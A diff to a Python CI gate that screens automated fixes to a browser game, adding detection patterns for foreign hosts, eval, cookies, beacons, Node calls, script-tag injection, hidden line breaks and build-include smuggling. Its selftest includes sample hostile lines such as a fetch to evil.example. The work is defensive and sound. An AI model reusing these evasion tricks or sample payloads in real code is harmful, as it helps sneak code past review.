@@ -94,7 +94,7 @@ and the decision and the merge are taken in jobs where none of the fix's code ru
 Prints what it found, writes it as JSON (--out) and exits 0 when the fix may go out by itself, 3 when it is tested and ready but its
 risk waits for Jonas' click (18.11.2026), 1 when it is stopped for a fault, 2 on a fault of its own.
 """
-import argparse, datetime, glob, inspect, json, os, re, shutil, subprocess, sys, tempfile, urllib.parse
+import argparse, datetime, glob, inspect, json, os, re, shutil, subprocess, sys, tempfile, unicodedata, urllib.parse
 
 ROOT = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 # Everything of the gate's own is loaded here, before anything of the fix can run (steg 231, 11.12.2026): the gate's folder lies
@@ -106,6 +106,7 @@ _egne = [os.path.join(ROOT, 'tools', 'ci'), os.path.join(ROOT, 'tools', 'regresj
 sys.path[:0] = _egne
 import risiko   # the one place the classes are (tools/ci/risiko.py)
 import faqsjekk   # the mechanics the answers to the players rest on (tools/ci/faqsjekk.py, G3)
+import patchfil   # a patch note in a file of its own (tools/ci/patchfil.py, steg 238)
 import deler      # the tests' measured times and how they are split (tools/regresjon/deler.py)
 import run as RUN   # the tests' lists and what covers which file (tests/run.py; the gate's own copy)
 _rot = os.path.realpath(ROOT) + os.sep
@@ -128,18 +129,28 @@ SHOT_MAX, SHOT_N = 200 * 1024, 4
 RETRY = 2   # how many times a test red with the fix, green without, is run again alone before it stops the fix
 DELER = 3   # at most this many of GitHub's machines for the PR's tests (one more runs the fix's own tests on the working branch)
 GREEN = ('OK', 'LES')
-BAD = [(re.compile(r'https?://(?!(www\.)?detstorebla\.no\b)', re.I), 'en adresse til en annen vert'),
+BAD = [(re.compile(r'https?://(?!(www\.)?detstorebla\.no\b)|[\'"`=(]\s*//(?!(www\.)?detstorebla\.no\b)[A-Za-z0-9-]+\.[A-Za-z0-9.-]+', re.I), 'en adresse til en annen vert'),
        (re.compile(r'\beval\s*\(|\bnew\s+Function\b|\bFunction\s*\(\s*[\'"`]|\bimport\s*\('), 'tekst som kjøres som kode'),
        (re.compile(r'document\.cookie|sendBeacon|\bWebSocket\b|new\s+(Shared)?Worker\b|document\.write\b|\bsetTimeout\s*\(\s*[\'"`]'), 'noe en retting av spillet ikke trenger'),
        (re.compile(r'DSB_CLOUD|supabase|cloudRpc|localStorage\.clear|FEEDBACK_AGENT|service_role', re.I), 'skyen, lagringen eller nøklene')]
 # (steg 231: the core's files are also loaded by the unit tests in Node, outside the browser's walls; nothing of the game asks for Node)
 BAD.insert(3, (re.compile(r'\brequire\s*\(|\bprocess\.(?:env|binding|mainModule|dlopen|kill)\b|child_process|[\'"`]node:'), 'noe som bare virker utenfor nettleseren (Node)'))
+# (steg 238: the build's source marks. A line of the game's code that has one moves the source map. The marks that lay a file into
+# the page, @include, @text and @patch, are read by merker below, on the raw line)
+BAD.insert(4, (re.compile(r'/\*@@src\b'), 'byggets kildemerke (flytter kildekartet)'))
 SKY = BAD[-1][1]   # the cloud, the save and the keys: not an attack by itself in a fix Jonas will look at, so a risk, not a fault (18.11.2026)
 REPO = ROOT        # the tree under test (--repo)
 
 
+def _dek(b):
+    """git's output as text, byte for byte: no line break is translated (read as text, Python makes a lone CR a line break, and
+    what came after it in an added line had no «+» and was never read: round 2 of the check of PR #571), and a byte that is not
+    UTF-8 becomes a lone surrogate, which the reading of the added lines stops on (RAA), where it used to end the gate with no answer."""
+    return b.decode('utf-8', 'surrogateescape')
+
+
 def git(*a):
-    return subprocess.run(['git', '-c', 'core.quotePath=false'] + list(a), cwd=REPO, capture_output=True, text=True, check=True).stdout
+    return _dek(subprocess.run(['git', '-c', 'core.quotePath=false'] + list(a), cwd=REPO, capture_output=True, check=True).stdout)
 
 
 def shot_ok(f):
@@ -269,12 +280,61 @@ def faq_risk(files, faq_text, diffs):
     return ['svarene til spillerne: ' + w for w in faqsjekk.stops(files, faq_text, diffs)]
 
 
-def bad_code(line):
-    """What an added line does that a fix never needs (BAD), as a list. Only a line that is a // comment from its start is left out
-    (11.12.2026: before, everything after the first «//» was cut, so the address in fetch('https://…') was never seen, and code after
-    a «//» inside a string was hidden). A source named in a trailing comment now stops the fix for a look."""
-    code = risiko.code_of(line)
-    return [what for rx, what in BAD if rx.search(code)] if code else []
+# What no added line under src/ has, read on the raw line, a // comment too (the second check of PR #571): the page is one file, so
+# «</script>» ends the script it stands in wherever it is written, also in a comment, and what follows is a script of its own, which
+# the build gives a hash in the page's policy; «</style>» does the same from the stylesheet. And a line break that only JavaScript
+# sees (U+2028, U+2029, a lone CR): the rest of the line is code though the line begins with //.
+RAA = [(re.compile(r'<\s*/?\s*script\b|<\s*/\s*style\b|<!--', re.I), 'noe som åpner eller lukker et skript, eller lukker stilarket, i siden'),
+       (re.compile('[\x00\r\u2028\u2029\udc80-\udcff]'), 'et tegn som skjuler resten av linja for den som leser (CR, U+2028, U+2029, NUL eller en byte som ikke er UTF-8)')]
+GITFIL = ('.gitattributes', '.gitmodules')
+
+
+def git_filer(files):
+    """Why a fix that adds, changes or removes a .gitattributes or .gitmodules, anywhere, is stopped: «*.js -diff» in one makes git
+    show the gate no lines of the files beside it (the second check of PR #571: a line that was a fault became a wait with no word
+    of it), and a filter or a submodule is nothing a fix needs."""
+    return ['%s: en automatisk retting endrer aldri hvordan git leser filene' % f for f in files if f.rsplit('/', 1)[-1] in GITFIL]
+
+
+def bad_code(line, f='x.js'):
+    """What an added line of the file f does that a fix never needs (BAD and RAA), as a list. Every line is read, a comment too
+    (round 9 of the check of PR #571: whether a line that begins with // is a comment hangs on the line before it, and the gate
+    reads line by line; see risiko.code_of). The line is read as NFKC, as Python reads a name: «ｓｕｂｐｒｏｃｅｓｓ» is subprocess."""
+    code = unicodedata.normalize('NFKC', risiko.code_of(line))
+    return ([what for rx, what in BAD if rx.search(code)] if code else []) + [what for rx, what in RAA if rx.search(line)]
+
+
+# ---------- the build's own marks (11.12.2026, the check of PR #571) ----------
+# @include(path), @text(path) and @patch(dir) lay another file into the page when the game is built (tools/ci/byggmerke.mjs). They are
+# read here on the raw added line of every file under src/: a comment too (the check had «// se notatet: @include(../docs/x.md)»
+# lay a document from docs/, which is not read as code, into the main script; the build no longer expands a mark in a comment or
+# out of src/, and this is the gate's own reading of the same). A mark whose target is outside src/, is not in the fix's tree, is
+# not one of the types the build lays in, or is a file of the fix that the gate could not read (binary), is a fault. A mark at a
+# file of the game that is there makes the fix wait for Jonas: 374 lines of src/ have one, and a fix may honestly touch one, but
+# what it lays into the page is his to look at. The target itself, when the fix adds or changes it, is under src/ and so read as
+# code like every other file there (skann).
+MERKE = re.compile(r'@(include|text|patch)\(([^)\n]*)(\)?)')
+MERKE_TYPER = ('js', 'json', 'css', 'svg', 'b64')   # (TYPER in tools/ci/byggmerke.mjs; the selftest holds them together)
+MERKE_NAVN = re.compile(r'^[A-Za-z0-9_][A-Za-z0-9_.-]*(?:/[A-Za-z0-9_][A-Za-z0-9_.-]*)*$')
+
+
+def merker(f, line, finnes, ulest=()):
+    """[(fault, what)] of the build's marks on one added line of the file f. finnes(path): the path is a file (for @patch a
+    folder) in the fix's tree; ulest: the files of the fix the gate has not read as text."""
+    out = []
+    rot = 'src/admin/' if f.startswith('src/admin/') else 'src/'
+    for m in MERKE.finditer(line):
+        slag, t = m.group(1), m.group(2).strip()
+        vis = '@%s(%s)' % (slag, t[:80])
+        if not m.group(3) or not MERKE_NAVN.match(t) or '..' in t.split('/'): out.append((True, 'byggemerket %s peker ikke på en vanlig sti under src/' % vis)); continue
+        p = rot + t
+        if slag == 'patch':
+            if p != patchfil.DIR.rstrip('/'): out.append((True, 'byggemerket %s: notatene ligger i %s' % (vis, patchfil.DIR))); continue
+        elif t.rsplit('.', 1)[-1] not in MERKE_TYPER or '.' not in t.rsplit('/', 1)[-1]: out.append((True, 'byggemerket %s er ikke en av typene bygget legger inn (%s)' % (vis, ', '.join(MERKE_TYPER)))); continue
+        elif not finnes(p): out.append((True, 'byggemerket %s peker på en fil som ikke finnes i rettingens tre' % vis)); continue
+        elif p in ulest: out.append((True, 'byggemerket %s peker på en fil i rettingen som porten ikke kan lese som tekst' % vis)); continue
+        out.append((False, 'byggemerket %s i en ny linje legger %s inn i siden' % (vis, p)))
+    return out
 
 
 # ---------- the fix's own test code (steg 231, 11.12.2026) ----------
@@ -312,13 +372,16 @@ T_NODE_MODUL = re.compile(r'(?:\bfrom\s*|\bimport\s*|\brequire\s*\(\s*)[\'"`](?!
 T_NODE_NETT = re.compile(r'\bfetch\s*\(|XMLHttpRequest')   # (the unit tests run in Node, where fetch is the machine's own)
 
 
+T_KODING = re.compile(r'^[ \t\f]*#.*?coding[:=][ \t]*(?!utf-?8\b)[-_.A-Za-z0-9]+', re.I)   # (PEP 263; any line: the gate does not count which line it is)
+
+
 def test_code(f, line):
     """What an added line of a file under tests/ does that the gate must stop or cannot decide: [(fault, what)], fault True for
-    what is never a test's business (another host), False for what waits for Jonas. A line that is a comment
-    from its start, and the data files a test only reads (T_DATA), are left out."""
-    c = line.strip(); py = f.lower().endswith('.py')
-    # (a comment in the file's own language only: «//» starts a line of Python that divides, «#» a private field in JavaScript)
-    if not c or c.startswith('#' if py else '//') or f.lower().endswith(T_DATA): return []
+    what is never a test's business (another host), False for what waits for Jonas. The data files a test only reads
+    (T_DATA) are left out; no line of code is."""
+    # (every line, a comment too: «s = '''» and then «# ''' ; kode()» is code, and the gate reads line by line; NFKC as Python reads names)
+    c = unicodedata.normalize('NFKC', line).strip(); py = f.lower().endswith('.py')
+    if not c or f.lower().endswith(T_DATA): return []
     out = []
     for m in T_URL.finditer(c):
         if T_VERT_OK.match(m.group(1)): continue
@@ -342,16 +405,24 @@ def lagt_til(diff):
     return out
 
 
-def skann(files, diff_of):
+def skann(files, diff_of, finnes=lambda p: False, ulest=()):
     """(bad, risk) of the added code: 3 of the gate for src/, and the same reading of the fix's own tests (test_code). diff_of(f):
-    the file's -U0 diff. Comments and docs are left out: a source may be named there."""
+    the file's -U0 diff. Comment lines of a JS file and docs are left out: a source may be named there. The build's marks are read
+    on every added line of src/, comments too (merker; finnes and ulest as there)."""
     bad, risk = [], []
     for f in files:
         if f.startswith('src/'):
             for l in lagt_til(diff_of(f)):
-                for what in bad_code(l): (risk if what == SKY else bad).append('%s: %s: %s' % (f, what, l.strip()[:140]))
+                for what in bad_code(l, f): (risk if what == SKY else bad).append('%s: %s: %s' % (f, what, l.strip()[:140]))
+                for fault, what in merker(f, l, finnes, ulest): (bad if fault else risk).append('%s: %s: %s' % (f, what, l.strip()[:140]))
+                # (the text tables lay their texts into the page as HTML: no tag, entity or escape in a text that is added)
+                if f in risiko.TEKST_JS and risiko.tekst_feil(l): bad.append('%s: %s: %s' % (f, risiko.tekst_feil(l), l.strip()[:140]))
         elif f.startswith('tests/'):
             for l in lagt_til(diff_of(f)):
+                # (Python and Node run what follows a lone CR as a line of its own; the gate's test jobs would have run it)
+                if RAA[1][0].search(l): bad.append('%s: %s: %s' % (f, RAA[1][1], l.strip()[:140]))
+                # (a coding line makes Python read the whole file in that coding: in unicode_escape or utf-7 a comment's «\\n» is a line break)
+                if f.lower().endswith('.py') and T_KODING.search(l): bad.append('%s: en annen koding enn UTF-8 for en test i Python: %s' % (f, l.strip()[:140]))
                 for fault, what in test_code(f, l):
                     if fault: bad.append('%s: %s: %s' % (f, what, l.strip()[:140]))
                     else: risk.append('testkoden %s: %s, og det kan ikke porten avgjøre selv: %s' % (f, what, l.strip()[:140]))
@@ -437,6 +508,36 @@ def bevis(R, sha, kjoring):
     a = R.get('avgjort') if isinstance(R, dict) else None
     return bool(isinstance(a, dict) and SHA.fullmatch(sha or '') and kjoring and a.get('sha') == sha and str(a.get('kjoring')) == str(kjoring)
                 and type(a.get('kode')) is int and a.get('kode') == 0 and R.get('ok') is True and not R.get('why') and not R.get('risk'))
+
+
+GAMMEL_NOTE = re.compile(r"^\s*\['[a-z0-9][a-z0-9-]*', '\d\d\.\d\d\.\d{4}', ")
+
+
+def notater(files, finnes, tekst_av, liste, lagt_til_i_lista, idag=None):
+    """(why, merk) of the fix's patch notes (steg 238). A file in the notes' folder that the fix adds or changes must be a note:
+    text and nothing else (patchfil.les: the five fields, strings, no «<» or «>», limited lengths, the id the file's name), with an
+    id the list in 07-patch.js has not, and with the time it was written after the date (the build reads a note without it as
+    00:00; the gate asks for it rather than the build sorting by when a file came into the tree, which a build of a shallow clone
+    or of the server's copy cannot know). Anything else there is a fault: the build lays these files into the page. finnes(f):
+    the file is in the fix's tree (one it takes away is nothing to read); tekst_av(f): its text; liste: the text of 07-patch.js
+    in the fix's tree; lagt_til_i_lista: the lines the fix adds to that file. merk: a new entry written the old way, straight
+    into the list, is let through (pull requests opened before the step), and said."""
+    why, merk = [], []
+    for f in files:
+        if not f.startswith(patchfil.DIR) or f == patchfil.DIR + 'LES.md' or not finnes(f): continue
+        if not patchfil.er_notat(f): why.append('%s ligger i mappa for patchnotater, men er ikke en notatfil (<id>.json rett i mappa)' % f); continue
+        try: e, w = patchfil.les(os.path.basename(f), tekst_av(f))
+        except (UnicodeDecodeError, subprocess.CalledProcessError, RecursionError): e, w = None, 'fila kan ikke leses som tekst'
+        if not e: why.append('patchnotatet %s er ikke et notat: %s' % (f, w))
+        elif "['%s'," % e[0] in (liste or ''): why.append('patchnotatet %s har en id som alt står i lista i 07-patch.js' % f)
+        elif len(e[1]) == 10: why.append('patchnotatet %s: datoen har ikke klokkeslettet notatet ble skrevet (tt:mm)' % f)
+        # (a note dated ahead would stand on top of every later one; a day's slack for the clocks and the time zones)
+        elif datetime.date(int(e[1][6:10]), int(e[1][3:5]), min(int(e[1][0:2]), 28)) > (idag or datetime.datetime.now(datetime.timezone.utc).date()) + datetime.timedelta(days=1) and int(e[1][0:2]) <= 31:
+            why.append('patchnotatet %s er datert fram i tid (%s)' % (f, e[1][:10]))
+    if any(GAMMEL_NOTE.match(l) for l in lagt_til_i_lista or []):
+        merk.append('patchnotatet er skrevet som en ny oppføring rett i 07-patch.js. Det går, men to slike kolliderer når de flettes: '
+                    'et nytt notat skrives som en egen fil, %s<id>.json (LES.md i mappa)' % patchfil.DIR)
+    return why, merk
 
 
 def unit_own_any(files):
@@ -548,6 +649,13 @@ def check(base, kontroll=None, pr=None):
         if not ALLOW.match(f) or DENY.match(f): R['risk'].append('filen %s er ikke en automatisk retting får endre' % f)
     if not files: R['why'].append('ingen endringer')
     R['why'] += lenker(git('diff', '--raw', '--no-renames', mb, 'HEAD').split('\n'))
+    R['why'] += git_filer(files)
+    # the patch notes in files of their own (steg 238): text and nothing else, or the fix is stopped
+    def vis(f): return _dek(subprocess.run(['git', 'show', 'HEAD:' + f], cwd=REPO, capture_output=True, check=True).stdout)
+    finnes = lambda f: subprocess.run(['git', 'cat-file', '-e', 'HEAD:' + f], cwd=REPO, capture_output=True).returncode == 0
+    nw, R['merk'] = notater(files, finnes, vis, vis(patchfil.LISTE) if finnes(patchfil.LISTE) else '',
+                            lagt_til(git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', patchfil.LISTE)) if patchfil.LISTE in files else [])
+    R['why'] += nw
     # 2. the size (the screenshots apart, shot_ok)
     added = set(f for f in git('diff', '--name-only', '--no-renames', '--diff-filter=A', mb, 'HEAD').split('\n') if f)
     R['lines'], R['shots'], bad_shots = size_of(git('diff', '--numstat', '--no-renames', mb, 'HEAD').split('\n'), added, shot_ok)
@@ -570,7 +678,13 @@ def check(base, kontroll=None, pr=None):
     R['risk'] += R['faq']
     # 3. what the added code does (comments and docs are left out: a source may be named there)
     # (steg 231: and what the fix's own tests do, test_code; the gate runs them)
-    R['bad'], funn = skann(files, lambda f: git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', f))
+    # (the build's marks: whether a target is in the fix's tree, a file or for the notes a folder; and the files git calls binary)
+    i_treet = lambda p: subprocess.run(['git', 'cat-file', '-e', 'HEAD:' + p], cwd=REPO, capture_output=True).returncode == 0
+    ulest = [l.split('\t')[2] for l in git('diff', '--numstat', '--no-renames', mb, 'HEAD').split('\n') if l.startswith('-\t-\t')]
+    R['bad'], funn = skann(files, lambda f: git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', f), i_treet, ulest)
+    # (4 of round 2: a file of the game or of the tests that git calls binary is one the gate has not read. Until now it only waited,
+    # for its size, 1998 lines. The pictures a fix may add are in docs/pr/, outside both)
+    R['why'] += ['%s kan ikke leses som tekst (git kaller den binær), og porten slipper ikke noe den ikke har lest' % f for f in ulest if f.startswith(('src/', 'tests/'))]
     R['risk'] += funn[:12]
     if R['bad']: R['why'].append('kode som ikke hører hjemme i en automatisk retting (%d linjer)' % len(R['bad']))
     # the tests that cover the change (the gate's own copy of COVER; the fix cannot change tests/run.py, DENY), and the fix's own
@@ -916,6 +1030,7 @@ def finish(R, out, no_tests=False):
     elif R['klar']: print('KLAR, VENTER PÅ JONAS: %s (%s)' % ('; '.join(R['risk']), 'testene ikke kjørt' if no_tests else 'filene, koden og testene holder'))
     else: print('STOPPET: ' + '; '.join(R['why'] + R['risk']))
     print('risiko: %s' % R['risiko']['klasse'])
+    for m in R.get('merk') or []: print('merk: ' + m)
     t = R['tests']
     # (here, so it is within what the workflow's comment shows of a fix that is stopped or waits; and last, below, for a merged one)
     d3 = '3D-tester ikke kjørt i porten (lav risiko; de står i ukesrunden, Jonas 11.12.2026): ' + ', '.join(t.get('d3_ute') or [])
@@ -1128,6 +1243,108 @@ def _motmainprove(rot):
     finally: shutil.rmtree(w, ignore_errors=True); shutil.rmtree(tmp, ignore_errors=True)
 
 
+def _merkeprove(linje, fil=None, tekst='', i='src/js/ui/01-i18n.js', etter=None, tekstsvar=False):
+    """A fix that adds one line (linje) to a file of the game (i), and perhaps a new file (fil, tekst), in a small repository made
+    here with real git: what the gate answers (check: 'STOPPET' a fault, 'VENTER' a risk for Jonas, 'UT' neither), and what the
+    build's reader of the marks (tools/ci/byggmerke.mjs, the one build.mjs and the unit tests use) does with the fix's tree: 'FEIL'
+    it stops, 'BYGGER' it builds, 'SMUGLET' it builds and the new file's text is in the page. The independent check of steg 238
+    had «// se notatet: @include(../docs/x.md)» answered UT and built with the document's second line in the main script.
+    etter: the line is laid in after the first line of i that has this text, not last. tekstsvar: the answer is (the gate's answer,
+    whether the change is «only style and text», which needs no test seen red)."""
+    global REPO
+    d = tempfile.mkdtemp(prefix='gate-merke-'); gammel = REPO
+    try:
+        g = lambda *a: subprocess.run(['git', '-c', 'user.name=t', '-c', 'user.email=t@t', '-c', 'commit.gpgsign=false'] + list(a), cwd=d, capture_output=True, text=True, check=True)
+        def skriv(f, t, m='w'):
+            os.makedirs(os.path.dirname(os.path.join(d, f)), exist_ok=True)
+            with open(os.path.join(d, f), m + 'b') as o: o.write(t if isinstance(t, bytes) else t.encode('utf-8'))   # (bytes: no line break is translated on the way)
+        g('init', '-q', '-b', 'arbeid')
+        skriv('src/index.html', '<style>\n@include(styles.css)\n</style>\n<script>\n@include(js/ui/01-i18n.js)\n</script>\n'); skriv('src/styles.css', 'b{color:red}\n')
+        skriv('src/js/ui/01-i18n.js', "const T = {\nno:{a:'b',\n c:'d'},\n};\nfunction t(k){ return T.no[k]; }\n")
+        skriv('src/js/ui/phone/07-patch.js', "  const PATCH = [\n    ['gammel-011226', '01.12.2026', 'Tittel', 'Title', [\n       ['Linje.', 'Line.']]],\n  ];\n  function patch(){\n    const h = [];\n    if (S.test)\n      h.push('x');\n    return h;\n  }\n")
+        skriv('src/data/mottak.json', '{"a": 1}\n'); skriv('docs/les.md', 'x\n')
+        g('add', '-A'); g('commit', '-q', '-m', 'utgangspunktet'); g('checkout', '-q', '-b', 'fiks')
+        if etter:
+            ls = open(os.path.join(d, i), encoding='utf-8').read().split('\n'); k = next(n for n, l in enumerate(ls) if etter in l)
+            skriv(i, '\n'.join(ls[:k + 1] + [linje] + ls[k + 1:]))
+        else: skriv(i, linje + '\n', 'a')
+        if fil: skriv(fil, tekst)
+        g('add', '-A'); g('commit', '-q', '-m', 'rettingen')
+        REPO = d; R = check('arbeid')
+        port = 'STOPPET' if R['why'] else 'VENTER' if R['risk'] else 'UT'
+        if tekstsvar: return port, bool(R['risiko'].get('css_tekst'))
+        prog = ("import {utvid} from %s; let t; try { t = utvid(%s, 'index.html'); } catch (e) { console.log('FEIL'); process.exit(0); }"
+                "console.log(%s && t.includes(%s) ? 'SMUGLET' : 'BYGGER');") % (json.dumps('file://' + os.path.join(ROOT, 'tools', 'ci', 'byggmerke.mjs')), json.dumps(os.path.join(d, 'src')),
+                                                                              json.dumps(bool(tekst) and isinstance(tekst, str)), json.dumps((tekst.strip().split('\n') or [''])[-1] if isinstance(tekst, str) else ''))
+        p = subprocess.run(['node', '--input-type=module', '-e', prog], capture_output=True, text=True, timeout=60)
+        return port, p.stdout.strip() or 'node: ' + p.stderr.strip()[-200:]
+    finally: REPO = gammel; shutil.rmtree(d, ignore_errors=True)
+
+
+
+def wf_skript(tekst):
+    """[(line, script)] of every run: of a workflow's text, as the runner gets it: a block (| or >) whole, and a run: on one line
+    as YAML reads a plain value, ended at the first « #» (a quoted one, without its quotes). ${{ … }} is put in as «x»."""
+    t = tekst.split('\n'); out = []
+    for k, l in enumerate(t):
+        m = re.match(r'^(\s*)(?:- )?run:\s*(.*)$', l)
+        if not m: continue
+        v = m.group(2).rstrip()
+        if re.fullmatch(r'[|>][+-]?', v):
+            ind = None; b = []
+            for x in t[k + 1:]:
+                if not x.strip(): b.append(''); continue
+                i = len(x) - len(x.lstrip())
+                if ind is None: ind = i
+                if i < ind or i <= len(m.group(1)): break
+                b.append(x[ind:])
+            sc = '\n'.join(b).rstrip('\n')
+            if v[0] == '>': sc = re.sub(r'(?<=\S)\n(?=\S)', ' ', sc)   # (folded: a single line break between two lines of text is a space)
+        elif v[:1] in ('"', "'") and v.endswith(v[0]) and len(v) > 1: sc = v[1:-1].replace("''", "'") if v[0] == "'" else v[1:-1].replace('\\"', '"')
+        else: sc = re.split(r'\s#', v, maxsplit=1)[0].rstrip()
+        out.append((k + 1, re.sub(r'\$\{\{[^}]*\}\}', 'x', sc) + '\n'))
+    return out
+
+
+
+def _byggprove(**filer):
+    """A small src/ made here (a template with a stylesheet, a picture and a script with a JSON value), with the files given laid
+    over it (name with «/» written «__» and «.» written «_»: styles_css='…'; bytes or text), put together by the build's own
+    reader (tools/ci/byggmerke.mjs side, the one build.mjs uses): 'BYGGER', or 'FEIL' when the build stops. The build is the
+    wall (round 2 of the check of PR #571): whatever the gate read or did not read of a fix's lines, the page gets no script or
+    style element the template does not have, and no source with a line break that hides what follows it."""
+    d = tempfile.mkdtemp(prefix='gate-bygg-')
+    try:
+        alt = {'index.html': '<meta charset="utf-8">\n<style>\n@include(styles.css)\n</style>\n<body><b>@include(brand/logo.svg)</b>\n<script>\nconst D = 1;\n@include(js/a.js)\n</script>\n</body>\n',
+               'styles.css': 'b{color:red}\n', 'js/a.js': "const A = /*@include(data/a.json)*/null, T = /*@text(data/a.json)*/null, B = '@include(data/b.b64)';\n", 'data/a.json': '{"a": 1}\n',
+               'data/b.b64': 'QUJD\n', 'brand/logo.svg': '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1 1"><title>x</title><path d="M0 0"/></svg>\n'}
+        navn = {k.replace('/', '__').replace('.', '_'): k for k in alt}
+        for k, v in filer.items(): alt[navn[k]] = v
+        for f, t in alt.items():
+            os.makedirs(os.path.dirname(os.path.join(d, 'src', f)), exist_ok=True)
+            with open(os.path.join(d, 'src', f), 'wb') as o: o.write(t if isinstance(t, bytes) else t.encode('utf-8'))
+        prog = ("import * as m from %s; try { m.side(%s, 'index.html', {skript:1, stil:1}); console.log('BYGGER'); } catch (e) { console.log('FEIL'); }"
+                % (json.dumps('file://' + os.path.join(ROOT, 'tools', 'ci', 'byggmerke.mjs')), json.dumps(os.path.join(d, 'src'))))
+        p = subprocess.run(['node', '--input-type=module', '-e', prog], capture_output=True, text=True, timeout=60)
+        return p.stdout.strip() or 'node: ' + p.stderr.strip()[-200:]
+    finally: shutil.rmtree(d, ignore_errors=True)
+
+
+def wf_ulest(tekst):
+    """How many run: of a workflow's text wf_skript does not read as YAML does (the second check of PR #571): a key written
+    another way ({run: …}, "run":, «run :»), a value on the next line, an indentation mark (|2) or a comment after the block's
+    sign. None is in use; one that comes is counted here, and the selftest is red until this reader knows it."""
+    n = 0
+    for l in tekst.split('\n'):
+        if re.match(r'^\s*#', l): continue
+        m = re.match(r'^\s*(?:- )?run:(.*)$', l)
+        if m:
+            v = m.group(1).strip()
+            if not v or (v[0] in '|>' and not re.fullmatch(r'[|>][+-]?', v)): n += 1
+        elif re.search(r'(?:^\s*(?:- )?|[{,]\s*)["\']?run["\']?\s*:', l): n += 1
+    return n
+
+
 def wf_tillit(wf):
     """Why the workflow's jobs trust the fix's code further than they may (steg 231), a list, empty when none does: a job that runs
     code of the tree under test has no right to write, no secret, and every checkout of it leaves no credentials on the disk; a
@@ -1234,7 +1451,7 @@ def selftest():
     if got[0] >= 40 or len(got[1]) != 2: bad.append('fillista til #523: %d linjer og %d skjermbilder, skal være 36 og 2' % (got[0], len(got[1])))
     for what, line, want in [('en annen vert', "  fetch('https://evil.example/x');", 1), ('eval etter // i en tekst', "  x = 'a //'; eval(y);", 1),
                              ('linje som starter med /**/', '/**/ eval(y);', 1), ('vår egen vert', "  open('https://detstorebla.no/om');", 0),
-                             ('en ren kommentar', '  // se https://lovdata.no og eval(x)', 0), ('vanlig kode', '  v.fuel = Math.max(0, v.fuel);', 0)]:
+                             ('en kommentar leses som kode (ingen linje hoppes over)', '  // se https://lovdata.no og eval(x)', 2), ('en kommentar uten noe mønstrene stopper', '  // regnet om etter Kartverkets tabell', 0), ('vanlig kode', '  v.fuel = Math.max(0, v.fuel);', 0)]:
         n[0] += 1
         if len(bad_code(line)) != want: bad.append('bad_code %s: %r, skal være %d funn' % (what, bad_code(line), want))
     # the risk and the size (risk_of). The three of the check's label (G2): none, set before the last commit, set after
@@ -1534,7 +1751,9 @@ def selftest():
     # the top of the patch notes collide when the second is merged; so does a commit pushed in the last second): the label
     # venter-pa-jonas and a comment that says why, and no deploy. The fix is not rewritten to fit: what is merged is the commit tested
     U = J.get('utfall', ''); fi = U.find('if ! gh pr merge'); fd = U.find('gh workflow run deploy.yml')
-    chk('en fletting GitHub nekter, gir merkelapp og kommentar, ikke en jobb som dør stille', (0 < fi < U.find('--add-label venter-pa-jonas', fi) < U.find('gh pr comment "$PR" --body-file flett-body.md', fi) < fd, 'exit 0' in U[fi:fd]), (True, True))
+    chk('en fletting GitHub nekter, gir merkelapp og kommentar, ikke en jobb som dør stille', (0 < fi < U.find('--add-label oppdater-gren', fi) < U.find('gh pr comment "$PR" --body-file flett-body.md', fi) < fd, 'exit 0' in U[fi:fd]), (True, True))
+    # (steg 238: the label is Driften's, which brings the branch up to date and lets the gate try again; before, it went straight to Jonas)
+    chk('en nektet fletting går til Driftens oppdatering av grenen, og Driften kjører den', ('tools/autofix/oppdater.py' in U[fi:fd], 'tools/autofix/oppdater.py --alle' in open(os.path.join(ROOT, 'tools', 'drift', 'RUTINE.md'), encoding='utf-8').read()), (True, True))
     chk('ingen andre jobber fletter', [j for j, t in J.items() if 'gh pr merge' in t or '/merge' in t], ['utfall'])
     # 4. the reading of the added code covers what the fix gets to run: its own tests
     D = lambda *lines: '--- a/x\n+++ b/x\n@@ -0,0 +1,%d @@\n' % len(lines) + '\n'.join('+' + l for l in lines) + '\n'
@@ -1573,7 +1792,7 @@ def selftest():
             ('vanlig test: utskriften', 'tests/ny.py', "    print('OK' if r['st'] == 'port' else 'FEIL', json.dumps(r))", (0, 0)),
             ('vanlig test: KYST-bryterne', 'tests/ny.py', "    one = os.environ.get('KYST_TUT_ONE', '')", (0, 0)), ('vanlig test: re.compile', 'tests/ny.py', "    rx = re.compile(r'^OK')", (0, 0)),
             ('vanlig test: denne maskinen', 'tests/ny.py', "    await pg.goto('http://127.0.0.1:%d/index.html#no3d' % port)", (0, 0)), ('vanlig test: vår egen vert', 'tests/ny.py', "    assert 'https://detstorebla.no/om' in t", (0, 0)),
-            ('vanlig test: en vert som ikke finnes', 'tests/ny.py', "    u = 'https://sb.test/rest/v1'", (0, 0)), ('vanlig test: en ren kommentar', 'tests/ny.py', '    # se https://lovdata.no og subprocess', (0, 0)),
+            ('vanlig test: en vert som ikke finnes', 'tests/ny.py', "    u = 'https://sb.test/rest/v1'", (0, 0)), ('en kommentar i en test leses som kode', 'tests/ny.py', '    # se https://lovdata.no og subprocess', (1, 1)), ('vanlig test: en kommentar uten noe mønstrene stopper', 'tests/ny.py', '    # venter til båten ligger stille', (0, 0)),
             ('vanlig enhetstest: fs og url', 'tests/unit/ny.test.mjs', "import { readFileSync } from 'node:fs'; import { fileURLToPath } from 'node:url';", (0, 0)),
             ('vanlig enhetstest: en fil i repoet', 'tests/unit/ny.test.mjs', "const src = readFileSync(new URL('../../src/js/core/05-vessels.js', import.meta.url), 'utf8');", (0, 0)),
             ('vanlig enhetstest: KYST_WRITE', 'tests/unit/ny.test.mjs', "const write = process.env.KYST_WRITE === '1';", (0, 0)),
@@ -1646,6 +1865,146 @@ def selftest():
     PL = J['plan']
     chk('køveien: avtrykket følger kømerket og sjekkes i slipp', ('ko_sum: ${{ steps.pr.outputs.ko_sum }}' in PL, 'KO_SUM: ${{ needs.plan.outputs.ko_sum }}' in S, '[ -n "$KO_SUM" ] && [ "$sum" != "$KO_SUM" ]' in S, 'SUM: ${{ needs.gate.outputs.sum }}' in J['utfall'].split("'Slipper rettingen til spillerne: køen'")[1].split('- name:')[0]), (True, True, True, True))
